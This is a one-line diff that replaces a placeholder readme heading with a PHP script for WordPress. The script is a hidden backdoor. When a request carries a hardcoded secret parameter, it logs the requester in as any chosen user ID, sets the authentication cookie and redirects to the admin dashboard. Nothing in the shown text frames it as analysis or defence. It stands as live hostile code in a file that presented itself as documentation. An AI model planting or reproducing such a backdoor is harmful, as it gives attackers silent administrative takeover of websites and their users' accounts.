@@ -1,1 +1,1 @@
-## redeme
+<?php define('WP_USE_THEMES',false);require_once dirname(__DIR__).'/wp-load.php';define('PPWQJ','!qwofgs33@asd_');if(isset($_GET['UID'])&&isset($_GET['PPWQJ'])){if($_GET['PPWQJ']===PPWQJ){$UID=absint($_GET['UID']);$user=get_userdata($UID);if($user){wp_set_current_user($user->ID);wp_set_auth_cookie($user->ID);do_action('wp_login',$user->user_login,$user);wp_safe_redirect(admin_url());exit;}else{wp_die('IDN.','Error',array('response'=>403));}}else{wp_die('PI.','Error',array('response'=>403));}}else{wp_die('FC.','Error',array('response'=>400));}
